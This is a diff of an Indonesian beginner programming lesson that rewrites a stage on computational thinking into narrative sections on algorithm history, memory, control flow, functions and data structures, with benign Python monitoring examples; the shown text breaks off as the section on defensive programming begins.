@@ -1,442 +1,483 @@
 ---
 i18n:
-  source: foundation/stage-03-computational-thinking-and-programming.md
-  source_hash: 89b3f9636e2d
-  status: translated
+  source_hash: c2ec3ef4faba
 ---
 
-# Tahap 3: Pemikiran dan Pemrograman Komputasi
+# Tahap 3: Pemikiran Komputasional dan Pemrograman
+**Arsitektur Pemikiran dan Skrip yang Hidup**
 
-> **Target Audiens**: Pemula mutlak yang telah menyelesaikan Tahap 0–2 (dasar-dasar arsitektur komputer, konsep sistem operasi, dan navigasi shell dasar) dan siap mempelajari cara berpikir secara algoritmik, menulis program Python 3, mengotomatisasi tugas di Bash, memproses teks, dan berinteraksi dengan file dan proses OS.
->
-> **Jembatan Domain**:
-> - [Domain A3: C, Kompilasi & ELF](../subjects/computer-science/a3-c-and-elf.md) (pemrograman sistem terkompilasi, tata letak memori, dan binari)
-> - [Domain G1: Bash & Pemrosesan Teks](../subjects/automation/g1-bash-and-text-processing.md) (skrip shell produksi, saluran pipa, `awk`/`sed`, dan otomatisasi)
+**Prasyarat**: [Tahap 0: Literasi Digital](stage-00-digital-computer-literacy.md) · [Tahap 1: Fondasi Komputasi](stage-01-computing-foundations.md) · [Tahap 2: Sistem Operasi & Linux](stage-02-os-and-linux-entry.md)  
+**Sasaran**: Menemukan bagaimana rasa ingin tahu manusia dan pemecahan masalah diterjemahkan menjadi instruksi mekanis, menelusuri silsilah algoritma sepanjang 1.200 tahun, menguasai alokasi memori dan struktur data dari prinsip pertama, mengendalikan alur kendali dan penanganan eksepsi defensif, memanfaatkan Bash dan Python sebagai perkakas rekayasa yang saling melengkapi, menyusun saluran pipa pemrosesan teks, menguraikan pola dengan ekspresi reguler, dan berinteraksi langsung dengan proses sistem operasi.  
+**Tahap Berikutnya**: [Tahap 4: Landasan Jaringan](stage-04-networking-foundations.md) · **Referensi**: [Buku Besar Transformasi Pembelajaran](../curriculum/soulful-transformation-ledger.md)
 
 ---
 
-## Cara Kerja Tahap Ini: Urutan Pemula 14 Langkah
+## 1. Si Jenius yang Bodoh: Mengapa Kita Menginstruksikan Mesin
 
-Pemrograman bukan tentang menghafal sintaksis—ini tentang **memecah masalah manusia yang ambigu menjadi instruksi langkah demi langkah yang tidak ambigu** yang dapat dijalankan oleh mesin secara deterministik. Tahap ini mengikuti urutan progresif 14 langkah:
+Bayangkan Anda mempekerjakan seorang asisten yang memiliki dua karakteristik yang mencengangkan. Pertama, ia sanggup melakukan lima miliar operasi aritmetika dalam waktu satu detik tanpa berkeringat sedikit pun. Kedua, ia sama sekali tidak memiliki akal sehat, tidak punya intuisi, dan tidak memahami makna dari apa pun yang ia kerjakan.
 
-1. **Langkah 1**: Mengapa Program Ada & Pemikiran Komputasi (Dekomposisi, Pengenalan Pola, Abstraksi)
-2. **Langkah 2**: Algoritma, Diagram Alir & Kode Pseudo
-3. **Langkah 3**: Variabel, Memori & Tipe Data
-4. **Langkah 4**: Logika Boolean & Percabangan Bersyarat (`if` / `elif` / `else`)
-5. **Langkah 5**: Iterasi & Loop (`for`, `while`, `break`, `continue`)
-6. **Langkah 6**: Fungsi, Cakupan & Modularitas
-7. **Langkah 7**: Struktur Data Inti (Daftar, Tupel, Kamus, Kumpulan)
-8. **Langkah 8**: Penanganan Kesalahan, Pengecualian & Pemikiran Defensif
-9. **Langkah 9**: Latihan Python 3 (Menulis, Menjalankan & Men-debug Skrip)
-10. **Langkah 10**: Dasar-Dasar Bash (Variabel, Kutipan, Kode Keluar & Alur Kontrol)
-11. **Langkah 11**: Pipa, Pengalihan & Pemrosesan Teks (`grep`, `cut`, `sort`, `uniq`, `sed`, `awk`)
-12. **Langkah 12**: Ekspresi Reguler (Mencocokkan Pola dengan Aman & Tepat)
-13. **Langkah 13**: File, Aliran & Interaksi Proses (Python + OS)
-14. **Langkah 14**: Proyek Mini Capstone & Pemeriksaan Verifikasi
+Jika Anda berkata kepada asisten ini, "Pergilah ke dapur dan ambilkan secangkir kopi," ia akan langsung berjalan lurus menabrak dinding terdekat, mematahkan hidungnya, dan tersungkur ke lantai karena Anda tidak menginstruksikannya untuk memutar kenop pintu terlebih dahulu. Jika Anda menyuruhnya, "Tunggulah sampai air mendidih," sementara kompor belum dinyalakan, ia akan berdiri mematung di dapur selamanya hingga mati karena dehidrasi.
+
+Unit Pemroses Pusat (CPU) di dalam komputer Anda adalah asisten tersebut.
+
+Prosesor modern adalah sebuah keajaiban fisika: miliaran transistor efek-medan silikon mikroskopis yang menyalakan dan memadamkan muatan listrik dalam hitungan pecahan nanodetik. Namun pada tingkat fisik, prosesor hanya memahami satu hal: apakah seutas kawat tembaga membawa tegangan listrik tinggi (~1.0V) atau tegangan listrik rendah (~0.0V). Ia tidak memiliki konsep tentang "halaman web", "sistem operasi", "basis data", atau "pelanggan".
+
+Ketika seorang insinyur sistem duduk di depan meja kerja, tugas mereka bukanlah sekadar "mengetik kode" demi melafalkan sintaksis. Tugas sejati mereka adalah menjembatani jurang yang sangat luas dan menakutkan antara **kehendak manusia yang samar dan ambigu** dengan **eksekusi fisik mesin yang sangat harfiah dan deterministik**.
+
+Kita menyebut disiplin ini sebagai **pemikiran komputasional** (*computational thinking*). Ini bukan nama bahasa pemrograman; ini adalah kebiasaan berpikir untuk mengurai situasi dunia nyata yang kacau dan berantakan menjadi potongan-potongan kausal yang terukur, mengenali pola-pola yang berulang, mengabaikan gangguan yang tidak relevan, dan merumuskan resep pasti yang dapat dieksekusi oleh sekumpulan transistor bisu untuk menghasilkan kebenaran yang sama persis setiap saat.
 
 ---
 
-## Langkah 1: Mengapa Ada Program & Pemikiran Komputasi
+## 2. Kata Berusia 1.200 Tahun: Silsilah Hidup dari Algoritma
 
-### Intuisi Bahasa Biasa
-CPU komputer cepat, patuh, dan sepenuhnya literal. Ia tidak dapat "mengerti maksud Anda". **Pemikiran komputasional** adalah keterampilan menerjemahkan tugas dunia nyata yang berantakan menjadi aturan pasti yang dapat diikuti mesin tanpa perlu menebak-nebak.
+Sebelum kita menulis satu baris kode Python atau Bash, kita harus mengajukan pertanyaan mendasar: dari manakah kosakata teknis kita berasal?
 
-### Empat Pilar Pemikiran Komputasi
-1. **Dekomposisi**: Memecah masalah besar menjadi sub-masalah kecil yang dapat dikelola.
-   - *Contoh*: "Pantau server web" diuraikan menjadi: (a) memeriksa apakah port 443 merespons, (b) mengukur waktu respons, (c) mencatat hasilnya dengan stempel waktu, (d) memperingatkan jika gagal 3 kali berturut-turut.
-2. **Pengenalan Pola**: Menemukan kesamaan di seluruh submasalah sehingga Anda tidak memecahkan masalah yang sama dua kali.
-   - *Contoh*: Pengecekan port 80, port 443, dan port 22 semuanya mengikuti pola yang sama: `connect(host, port) -> success/fail`.
-3. **Abstraksi**: Menyembunyikan detail yang tidak relevan sehingga Anda dapat fokus pada hal yang penting saat ini.
-   - *Contoh*: Saat memeriksa apakah suatu file ada, Anda tidak perlu memikirkan sinyal listrik SATA atau bitmap inode ext4; Anda bertanya pada OS: `does_file_exist("/etc/hosts")`.
-4. **Desain Algoritma**: Menulis urutan langkah yang eksplisit dan berurutan yang diakhiri dengan jawaban yang benar.
+Setiap kali insinyur modern mendiskusikan perangkat lunak, dua kata selalu muncul berulang kali: **algoritma** (*algorithm*) dan **aljabar** (*algebra*). Keduanya tidak lahir di Silicon Valley, tidak di Bell Labs, dan tidak di laboratorium militer Perang Dunia II. Keduanya lahir lebih dari dua belas abad yang lalu di oasis intelektual Bagdad abad ke-9.
 
----
+Sekitar tahun 820 Masehi, seorang ilmuwan dan polimatik Persia bernama **Muḥammad ibn Mūsā al-Khwārizmī** bekerja di *Bayt al-Ḥikma* (Rumah Kebijaksanaan / Baitul Hikmah). Al-Khwarizmi berhadapan dengan masalah-masalah praktis manusia yang rumit: bagaimana membagi harta warisan menurut hukum yang berlapis, bagaimana mengukur ulang bidang tanah setelah banjir tahunan sungai, bagaimana menghitung laba perdagangan, dan bagaimana memperkirakan lintasan benda langit.
 
-## Langkah 2: Algoritma, Diagram Alir & Kode Pseudo
+Untuk menyelesaikan masalah-masalah ini, ia menulis dua risalah monumental:
 
-**Algoritma** adalah rangkaian langkah yang terbatas dan tidak ambigu yang mengubah **input** menjadi **output**.
+Pertama, *Kitāb al-Jamʿ wat-Tafrīq bi-Ḥisāb al-Hind* ("Buku Penjumlahan dan Pengurangan Menurut Perhitungan Hindu"). Dalam naskah ini, ia memperkenalkan sistem bilangan posisional desimal (termasuk konsep angka nol, *ṣifr*) ke dunia Barat. Yang lebih penting, ia menyusun prosedur langkah-demi-langkah yang mekanis untuk melakukan operasi aritmetika di atas kertas. Ketika teks ini diterjemahkan ke dalam bahasa Latin pada abad ke-12, kalimat pembukanya berbunyi: *Dixit Algorizmi* ("Beginilah kata Al-Khwarizmi"). Para matematikawan Eropa mulai menyebut prosedur langkah-demi-langkah itu sebagai *algorismus*, yang setelah berabad-abad mengalami evolusi fonetik menjadi kata modern kita: **algoritma** (*algorithm*).
 
-### Berpikir Visual dengan Diagram Alir
-Sebelum mengetik kode, teknisi sering kali membuat sketsa diagram alur untuk memverifikasi jalur logika—terutama kasus edge:
+Kedua, ia menulis *Al-Kitāb al-mukhtaṣar fī ḥisāb al-jabr wal-muqābala* ("Buku Ringkas Perhitungan dengan Penyelesaian dan Penyeimbangan"). Kata Arab **_al-jabr_** secara harfiah bermakna "penyatuan kembali bagian-bagian yang patah" atau "penyambungan tulang yang retak". Dalam matematika, kata ini merujuk pada pemindahan suku bernilai negatif ke sisi lain persamaan untuk memulihkan keseimbangan. Kata tunggal itulah yang melahirkan kata **aljabar** (*algebra*).
+
+Ketika Anda menulis persamaan dalam kode atau merancang prosedur untuk membedah log server, Anda sesungguhnya sedang mempraktikkan seni intelektual dari Bagdad abad ke-9.
+
+Pada tahun 1840-an, **Ada Lovelace** menyadari bahwa Mesin Analitis mekanis milik Charles Babbage sanggup memanipulasi simbol yang mewakili nada musik atau huruf, bukan sekadar angka. Ia menerbitkan apa yang diakui sebagai algoritma komputer pertama di dunia—sebuah prosedur langkah-demi-langkah untuk menghitung bilangan Bernoulli. Seabad kemudian, pada tahun 1936, **Alan Turing** memformalkan algoritma secara matematis sebagai mesin abstrak yang membaca dan menulis simbol pada pita tanpa batas.
+
+Sebuah **algoritma** pada hakikatnya adalah ini: **urutan langkah yang berhingga, tidak ambigu, dan deterministik yang mengubah masukan yang diketahui menjadi keluaran yang dapat diprediksi.**
 
 ```mermaid
 flowchart TD
-    A(["Start"]) --> B["Read disk_usage_percent"]
-    B --> C{"disk_usage_percent >= 90?"}
-    C -- "Yes" --> D["Print CRITICAL alert"]
-    C -- "No" --> E{"disk_usage_percent >= 75?"}
-    E -- "Yes" --> F["Print WARNING alert"]
-    E -- "No" --> G["Print OK"]
-    D --> H(["End"])
-    F --> H
-    G --> H
+    A(["Incident Detected: Web Request Failing"]) --> B["Check Network Interface & Link State"]
+    B --> C{"Interface Up & Carrier Detected?"}
+    C -- "No" --> D["Alert: Physical Link Down"]
+    C -- "Yes" --> E["Query Service Health Endpoint"]
+    E --> F{"HTTP Status Code == 200?"}
+    F -- "Yes" --> G["Report: Service Operational"]
+    F -- "No" --> H{"Failure Count >= 3?"}
+    H -- "Yes" --> I["Trigger PagerDuty Escalation"]
+    H -- "No" --> J["Increment Failure Counter & Sleep 5s"]
+    J --> E
 ```
 
-
-### Pseudocode: Berpikir Tanpa Kebisingan Sintaks
-**Pseudocode** terlihat seperti bahasa Inggris terstruktur. Tidak ada kompiler untuk pseudocode; itu ada untuk *manusia* untuk memverifikasi logika:
+Ketika seorang insinyur memetakan prosedur diagnostik ke dalam kode semu (*pseudocode*), mereka sedang merancang algoritma sebelum terbebani oleh sintaksis:
 
 ```text
-FUNCTION check_disk(usage_percent):
-    IF usage_percent < 0 OR usage_percent > 100:
-        RETURN "INVALID INPUT"
-    IF usage_percent >= 90:
-        RETURN "CRITICAL"
-    ELSE IF usage_percent >= 75:
-        RETURN "WARNING"
-    ELSE:
-        RETURN "OK"
+FUNCTION monitor_endpoint(target_url, max_retries):
+    failures = 0
+    WHILE failures < max_retries:
+        response = send_http_get(target_url, timeout=2.0)
+        IF response.status_code == 200:
+            RETURN "HEALTHY"
+        ELSE:
+            failures = failures + 1
+            log_warning("Probe failed (" + failures + "/" + max_retries + ")")
+            sleep(5)
+    RETURN "UNHEALTHY"
 ```
-
-
-> **Kebiasaan Teknik**: Selalu uji pseudocode Anda secara mental dengan **nilai batas** (`-1`, `0`, `74`, `75`, `89`, `90`, `100`, `101`) sebelum menulis kode sebenarnya. Sebagian besar bug produksi hidup di batas (`>` vs `>=`).
 
 ---
 
-## Langkah 3: Variabel, Memori & Tipe Data
+## 3. Anatomi Memori: Kotak, Label, dan Tegangan Listrik
 
-### Apa itu Variabel?
-**Variabel** adalah label bernama yang melekat pada nilai yang disimpan dalam memori (RAM). Di Python, anggaplah variabel sebagai catatan tempel yang dilampirkan ke objek di memori.
+Apa yang sebenarnya terjadi di dalam komputer Anda saat Anda menulis baris kode seperti `port = 8080`?
 
-### Tipe Data Dasar
-Setiap nilai memiliki **tipe**, yang menentukan operasi apa yang sah di dalamnya:
+Di dalam keping RAM fisik, tidak ada benda bernama "variabel". Yang ada hanyalah jejaring raksasa berisi kapasitor dan transistor mikroskopis yang ditata layaknya kotak pos bernomor di sepanjang jalan tanpa ujung. Setiap kelompok 8-bit (satu bita) memiliki alamat fisik numerik mutlak, seperti `0x7ffee4b28a10`.
 
-| Ketik | Nama Piton | Contoh | Apa yang Diwakilinya | Kesalahan Umum |
-| :--- | :--- | :--- | :--- | :--- |
-| **Bilangan Bulat** | `int` | `0`, `42`, `-7`, `65535` | Bilangan bulat (port, PID, jumlah) | Membagi dua int dengan `/` menghasilkan `float` dengan Python 3 (`5 / 2 == 2.5`) |
-| **Titik Mengambang** | `float` | `3.14`, `0.01`, `-9.8` | Bilangan real dengan desimal (beban CPU, latensi) | Ketidakakuratan pembulatan biner (tepatnya `0.1 + 0.2 != 0.3`) |
-| **Tali** | `str` | `"eth0"`, `'192.168.1.1'` | Teks (nama host, jalur file, baris log) | `"10" + "20"` adalah `"1020"` (rangkaian), BUKAN `30` |
-| **Boolean** | `bool` | `True`, `False` | Nilai kebenaran logis | Peka huruf besar-kecil dengan Python (`True`, bukan `true`) |
-| **Tidak ada** | `NoneType` | `None` | Tidak adanya nilai secara eksplisit | Memanggil metode pada `None` memunculkan `AttributeError` |
+Ketika Anda menulis kode dalam bahasa tingkat tinggi seperti Python, penerjemah (*interpreter*) bertindak sebagai pengelola lahan:
+1. Ia meminta sebidang memori dari tumpukan (*heap*) sistem operasi.
+2. Ia menuliskan pola bit untuk bilangan bulat `8080` ke dalam sel-sel memori tersebut.
+3. Ia membuat entri pada tabel simbol internal yang menghubungkan nama ramah-manusia `port` ke alamat memori fisik tersebut.
+
+Sebuah **variabel** bukanlah data itu sendiri; variabel adalah **nama referensi** yang menunjuk ke suatu nilai yang bersemayam di dalam memori fisik.
 
 ```python
-hostname = "web-01"       # str
-ssh_port = 22             # int
-load_avg = 1.45           # float
-is_healthy = True         # bool
+hostname = "web-01"       # str: text label identifying the server
+ssh_port = 22             # int: whole integer identifying the transport port
+load_avg = 1.45           # float: real decimal representing 1-minute load
+is_healthy = True         # bool: discrete boolean truth state
+cluster_leader = None     # NoneType: explicit absence of an elected master
 
-# Type conversion (explicit casting)
-port_text = str(ssh_port)       # "22"
-user_port = int("8080")         # 8080
+# Explicit type conversion across boundaries
+port_as_string = str(ssh_port)       # Converts integer 22 to string "22"
+configured_port = int("8080")        # Parses numeric string into integer 8080
 ```
 
+### Mengapa Tipe Data Diciptakan
+Mengapa Python atau bahasa lainnya memaksa kita peduli apakah suatu nilai bertipe `int`, `float`, `str`, atau `bool`?
+
+Karena di dalam silikon fisik, **semua data hanyalah deretan angka 1 dan 0.**
+
+Jika Anda memeriksa empat bita mentah di dalam RAM dan melihat pola biner `01000001 01000010 01000011 01000100`, apakah itu?
+- Jika CPU menafsirkannya sebagai bilangan bulat, nilainya adalah `1,094,861,636`.
+- Jika CPU menafsirkannya sebagai teks ASCII, nilainya adalah `"ABCD"`.
+- Jika CPU mengeksekusinya sebagai kode mesin, itu adalah rangkaian instruksi x86 (`inc ecx`, `inc edx`, dan seterusnya).
+
+**Tipe data** adalah lensa interpretasi. Tipe data memberi tahu kompilator atau penerjemah instruksi CPU fisik mana yang harus dijalankan: apakah mengirim bita tersebut ke Arithmetic Logic Unit (ALU) bilangan bulat, mengarahkannya ke Floating-Point Unit (FPU), atau menanganinya sebagai larik karakter teks.
+
+Membagi dua bilangan bulat dalam Python 3 (`5 / 2`) secara sengaja menghasilkan `float` (`2.5`) untuk mencegah pemotongan nilai diam-diam (*silent truncation*). Sebaliknya, aritmetika floating-point komputer merepresentasikan pecahan desimal menggunakan kelipatan pangkat dua (standar IEEE 754), yang berarti angka seperti `0.1` tidak dapat disimpan dengan presisi tak hingga. Hal inilah yang menjelaskan mengapa operasi `0.1 + 0.2` di hampir semua bahasa pemrograman menghasilkan `0.30000000000000004` dan bukannya tepat `0.3`.
 
 ---
 
-## Langkah 4: Logika Boolean & Percabangan Bersyarat
+## 4. Wesel Kereta dan Roda yang Berputar: Alur Kendali
 
-Program mengambil keputusan menggunakan **ekspresi Boolean**—pernyataan yang bernilai `True` atau `False`.
+Sebuah program yang dieksekusi baris demi baris dari atas ke bawah tanpa variasi tidak lebih dari sekadar rekaman pita kaset. Yang memberikan perangkat lunak kekuatan untuk merespons dunia yang bergejolak adalah **alur kendali** (*control flow*): kemampuan untuk mengubah jalurnya melintasi memori berdasarkan kondisi yang berubah.
 
-### Perbandingan & Operator Logika
-- **Perbandingan**: `==` (sama), `!=` (tidak sama), `<`, `<=`, `>`, `>=`
-  - *Peringatan*: `=` adalah **tugas** (`x = 5`); `==` adalah **perbandingan** (`x == 5`).
-- **Kombinator logis**:
-  - `and`: `True` hanya jika **kedua sisi** adalah `True`
-  - `or`: `True` jika **setidaknya satu** sisinya adalah `True`
-  - `not`: Membalik `True` ke `False` dan sebaliknya
+### Wesel Kereta Api: Percabangan Bersyarat
+Pada tahun 1854, matematikawan Inggris **George Boole** menerbitkan *An Investigation of the Laws of Thought*, yang membuktikan bahwa seluruh kesimpulan logis manusia dapat disederhanakan menjadi dua keadaan biner: `True` dan `False` (1 dan 0).
 
-### Bercabang dengan Python
-Python menggunakan **lekukan (4 spasi)** untuk menentukan baris mana yang termasuk dalam cabang:
+Dalam perangkat lunak, pernyataan bersyarat (`if`, `elif`, `else`) bekerja persis seperti wesel rel kereta api mekanis. Kereta meluncur kencang di atas rel; ketika tiba di persimpangan, sebuah relai listrik memeriksa kondisi dunia. Jika ekspresi bernilai `True`, rel berpindah ke kiri; jika tidak, kereta melanjutkan lajunya ke kanan.
 
 ```python
-cpu_percent = 85
-memory_percent = 92
+cpu_percent = 88.5
+memory_percent = 94.2
 
-if cpu_percent > 90 and memory_percent > 90:
-    print("CRITICAL: Both CPU and RAM exhausted")
-elif cpu_percent > 90 or memory_percent > 90:
-    print("WARNING: One resource is critically high")
+if cpu_percent > 90.0 and memory_percent > 90.0:
+    print("CRITICAL: Both CPU and memory exhausted. System collapse imminent.")
+elif cpu_percent > 90.0 or memory_percent > 90.0:
+    print("WARNING: Single resource bottleneck detected. Investigate process table.")
 else:
-    print("OK: Resources within normal bounds")
+    print("OK: System resource consumption within nominal operational bounds.")
 ```
 
+> **Perangkap Titik Batas**: Mayoritas besar insiden kerusakan sistem di lingkungan produksi terjadi pada nilai ambang batas (*boundary values*). Apakah peringatan dipicu saat `cpu_percent > 90` atau `cpu_percent >= 90`? Jika ambang batasnya adalah 90.0, nilai tepat 90.0 akan memicu perilaku yang bertolak belakang bergantung pada apakah Anda menyertakan operator kesetaraan `=`. Selalulah menguji logika Anda terhadap titik-titik batas paling kritis.
 
----
+### Roda yang Berputar: Iterasi dan Perulangan
+Insinyur membangun otomatisasi agar manusia tidak perlu melakukan pekerjaan kasar yang berulang-ulang. Perulangan (*loop*) memberi program kekuatan untuk memutar rangkaian instruksi secara berkesinambungan:
 
-## Langkah 5: Iterasi & Perulangan
-
-Loop memungkinkan program mengulangi suatu tindakan tanpa menduplikasi kode.
-
-### `for` Loop (Urutan / Hitungan Diketahui)
-Gunakan `for` saat melakukan iterasi pada koleksi atau rentang tetap:
+- **Perulangan `for`**: Digunakan saat batas atau koleksi data telah diketahui sebelumnya (menelusuri daftar server, membaca baris-baris berkas, mengiterasi rentang numerik `range`).
+- **Perulangan `while`**: Digunakan ketika pengulangan dikendalikan oleh kondisi eksternal yang tidak dapat diprediksi waktunya (menunggu soket jaringan terbuka, mencoba ulang operasi hingga sukses atau batas waktu habis).
 
 ```python
-servers = ["web-01", "web-02", "db-01"]
-for server in servers:
-    print(f"Checking health of {server}...")
+# Iterating across a known sequence of hostnames
+nodes = ["node-01.infra", "node-02.infra", "node-03.infra"]
+for node in nodes:
+    print(f"Pinging heartbeat interface on {node}...")
 
-# Counting 1 to 5 (range stops BEFORE the second argument)
-for attempt in range(1, 6):
-    print(f"Connection attempt {attempt}")
-```
-
-
-### `while` Loop (Berbasis Kondisi)
-Gunakan `while` jika Anda tidak mengetahui sebelumnya berapa banyak iterasi yang diperlukan:
-
-```python
+# Polling an unstable socket with a maximum retry guard
 retries = 0
 connected = False
 
 while not connected and retries < 3:
     retries += 1
-    print(f"Retry #{retries}")
-    # Simulate success on 2nd try
+    print(f"Connection attempt {retries} of 3...")
     if retries == 2:
         connected = True
+        print("TCP handshake established successfully.")
 ```
 
+Dua kata kunci dapat mengubah perilaku perulangan di tengah jalan:
+- `break`: Menghancurkan perulangan seketika itu juga, melompatkan eksekusi ke baris pertama di luar blok perulangan.
+- `continue`: Menggugurkan sisa instruksi pada putaran saat ini dan langsung melompat ke awal siklus berikutnya.
 
-### Kontrol Lingkaran: `break` dan `continue`
-- `break`: Segera keluar dari loop.
-- `continue`: Melewati sisa iterasi saat ini dan melompat ke iterasi berikutnya.
-
-> **Bahaya Loop Tak Terbatas**: Selalu pastikan kondisi loop `while` pada akhirnya bisa menjadi `False` (atau memiliki penjaga `break` / max-retry).
+Perulangan `while` yang tidak terikat dan kondisi keluarnya tidak pernah menjadi `False` akan berubah menjadi **perulangan tak terhingga** (*infinite loop*), membebani 100% inti CPU dan mencekik penjadwal proses (*process scheduler*). Setiap perulangan `while` wajib memiliki jaminan terminasi yang pasti.
 
 ---
 
-## Langkah 6: Fungsi, Ruang Lingkup & Modularitas
+## 5. Ruang Bersih: Fungsi, Cakupan, dan Call Stack
 
-**fungsi** adalah blok kode bernama yang dapat digunakan kembali yang mengambil **parameter** (input), melakukan pekerjaan, dan secara opsional mengembalikan **hasil** (`return`).
+Pada dekade-dekade awal komputasi, para pemrogram menulis kode menggunakan nomor baris dan melompat ke sana kemari di seluruh berkas menggunakan perintah `GOTO`. Hasilnya adalah apa yang dikutuk oleh perintis ilmu komputer **Edsger W. Dijkstra** pada tahun 1968 sebagai "kode spageti" (*spaghetti code*): benang kusut yang kacau dan mustahil dirawat, di mana mengubah variabel di baris 20 dapat merusak kalkulasi di baris 4.000 tanpa disadari.
+
+Penawarnya adalah **pemrograman terstruktur** dan penemuan **fungsi** (*function*).
+
+Sebuah fungsi adalah bengkel kerja mandiri yang memiliki nama. Ia menerima masukan yang dinyatakan secara eksplisit (**parameter**), melakukan transformasi tertentu secara terisolasi, dan mengembalikan sebuah hasil (**return**).
 
 ```python
-def is_valid_port(port):
-    """Return True if port is in valid TCP/UDP range 1..65535."""
-    return isinstance(port, int) and 1 <= port <= 65535
+def validate_port_number(port):
+    """Validate whether an integer represents a legal TCP/UDP port (1..65535)."""
+    if not isinstance(port, int):
+        return False
+    return 1 <= port <= 65535
 
-print(is_valid_port(443))    # True
-print(is_valid_port(70000))  # False
+print(validate_port_number(443))    # True: valid HTTPS port
+print(validate_port_number(70000))  # False: exceeds 16-bit unsigned integer maximum
 ```
 
+### Call Stack dalam Memori Fisik
+Bagaimana CPU mencatat ke mana ia harus kembali saat sebuah fungsi selesai bekerja?
 
-### Cakupan Variabel
-- **Cakupan lokal**: Variabel yang dibuat di dalam suatu fungsi hanya ada *saat fungsi tersebut berjalan. Mereka menghilang ketika fungsinya kembali.
-- **Cakupan global**: Variabel yang ditentukan di tingkat atas skrip. Mengandalkan variabel global di dalam fungsi membuat kode menjadi rapuh dan sulit untuk diuji—lebih memilih meneruskan parameter dan mengembalikan nilai.
+CPU menggunakan wilayah memori perangkat keras fundamental yang disebut **call stack** (tumpukan panggilan). Bayangkan ini seperti tumpukan baki pegas di kafetaria:
+
+1. Ketika sebuah fungsi dipanggil, CPU mendorong sebuah **stack frame** (kerangka tumpukan) baru ke puncak tumpukan. Kerangka ini memuat argumen yang masuk, variabel lokal fungsi, dan alamat memori instruksi yang memanggilnya.
+2. Fungsi berjalan di dalam ruang pribadi ini. Variabel lokal hanya ada di dalam kerangka kerja ini.
+3. Ketika fungsi menemui instruksi `return`, CPU mencabut kerangka tersebut dari tumpukan dan membuangnya. Variabel lokal menguap dari memori, dan CPU melanjutkan eksekusi tepat di titik di mana ia meninggalkannya.
+
+Pemisahan ranah ini disebut **cakupan variabel** (*variable scope*). Variabel yang dibuat di dalam fungsi bersifat **lokal** (*local*); variabel yang dibuat di tingkat teratas berkas bersifat **global** (*global*). Mengandalkan variabel global di dalam fungsi akan menghancurkan modularitas dan menciptakan keterikatan tersembunyi yang membuat proses pencarian kutu (*debugging*) menjadi mimpi buruk.
 
 ---
 
-## Langkah 7: Struktur Data Inti
+## 6. Lemari Penyimpanan Memori: Memilih Struktur Data yang Tepat
 
-Memilih struktur data yang tepat membuat program menjadi bersih dan cepat:
+Data tidak bersemayam sebagai angka-angka bulat terisolasi yang mengapung di ruang hampa. Untuk memodelkan infrastruktur nyata—kluster server, tabel perutean, sesi pengguna—kita harus mengorganisasikan data ke dalam wadah koleksi.
 
-| Struktur | Sintaks | Dipesan? | Yg mungkin berubah? | Duplikat? | Kasus Penggunaan Terbaik |
-| :--- | :--- | :--- | :--- | :--- | :--- |
-| **Daftar** | `["a", "b"]` | Ya | Ya | Ya | Urutan item yang diurutkan (baris log, daftar server) |
-| **Tupel** | `("10.0.0.1", 22)` | Ya | **Tidak** | Ya | Memperbaiki catatan yang tidak boleh berubah (host, pasangan port) |
-| **Kamus** | `{"eth0": "up"}` | Perintah penyisipan | Ya | Kunci: Tidak | Pencarian nilai kunci (nama host -> IP, pengaturan konfigurasi) |
-| **Setel** | `{"22", "80", "443"}` | Tidak | Ya | **Tidak** | Keanggotaan unik & matematika yang ditetapkan (IP unik, port terbuka) |
+Dalam dunia komputasi, tidak ada satu pun struktur data yang "paling sempurna". Setiap struktur merupakan kompromi rekayasa antara kecepatan pencarian, konsumsi memori, keterurutan, dan kemampuan ubah (*mutability*):
+
+- **List (`list`)**: Rangkaian elemen dinamis dan terurut yang diapit tanda kurung siku `[ ]`. Sangat tepat saat urutan memiliki arti penting (misalnya jejak waktu dalam log peristiwa). Elemen dapat ditambahkan, diubah, atau dihapus.
+- **Tuple (`tuple`)**: Rekaman data terurut yang tidak dapat diubah (*immutable*) dan diapit tanda kurung biasa `( )`. Sekali dibuat, isinya tidak dapat dimodifikasi. Sempurna untuk data permanen yang tidak boleh berubah secara tak sengaja (misalnya pasangan `(ip_address, port)`).
+- **Dictionary (`dict`)**: Peta asosiatif pasangan kunci-nilai (*key-value*) yang diapit kurung kurawal `{ }`. Di balik layar, Python menggunakan struktur **hash table** yang dioptimalkan, memungkinkan CPU menemukan nilai apa pun berdasarkan kuncinya dalam waktu konstan yang instan ($O(1)$), baik saat kamus tersebut memuat lima kunci maupun lima juta kunci.
+- **Set (`set`)**: Koleksi elemen unik tanpa urutan tertentu yang diapit kurung kurawal `{ }`. Menambahkan elemen duplikat tidak akan memberikan efek apa pun. Digunakan untuk deduplikasi cepat dan operasi himpunan matematis (irisan, gabungan, selisih).
 
 ```python
-# Dictionary example: mapping service names to ports
-service_ports = {
+# Dictionaries: O(1) key-value associative lookups
+service_registry = {
     "ssh": 22,
+    "dns": 53,
     "http": 80,
     "https": 443,
 }
 
-# Safe lookup with .get() avoids KeyError if key is missing
-dns_port = service_ports.get("dns", 53)
+# The .get() method safely retrieves a value or returns a default fallback
+ldap_port = service_registry.get("ldap", 389)
 
-# Set example: deduplicating IP addresses from a log
-raw_ips = ["10.0.0.5", "10.0.0.8", "10.0.0.5", "10.0.0.9"]
-unique_ips = set(raw_ips)  # {"10.0.0.5", "10.0.0.8", "10.0.0.9"}
+# Sets: Collapsing duplicates down to unique identity
+raw_connections = ["10.0.0.5", "10.0.0.8", "10.0.0.5", "10.0.0.12", "10.0.0.8"]
+unique_remote_hosts = set(raw_connections)  # {"10.0.0.5", "10.0.0.8", "10.0.0.12"}
 ```
-
 
 ---
 
-## Langkah 8: Penanganan Kesalahan & Pemikiran Defensif
+## 7. Saat Dunia Runtuh: Pemrograman Defensif dan Eksepsi
 
-Sistem nyata gagal: file hilang, waktu jaringan habis, pengguna mengetik `"abc"` alih-alih `"22"`. **Pemrograman defensif** mengantisipasi kegagalan, bukannya mengalami error dengan penelusuran balik yang buruk.
+Pemrogram pemula mengira dunia infrastruktur itu ramah: bahwa berkas konfigurasi selalu tersedia, jaringan tidak pernah kehilangan paket data, dan pengguna tidak akan pernah mengetik `"potato"` ke dalam kolom nomor port.
 
-### `try` / `except` / `finally`
+Insinyur sistem mengetahui bahwa dunia nyata itu kacau, berbahaya, dan selalu berada di ambang kegagalan.
+
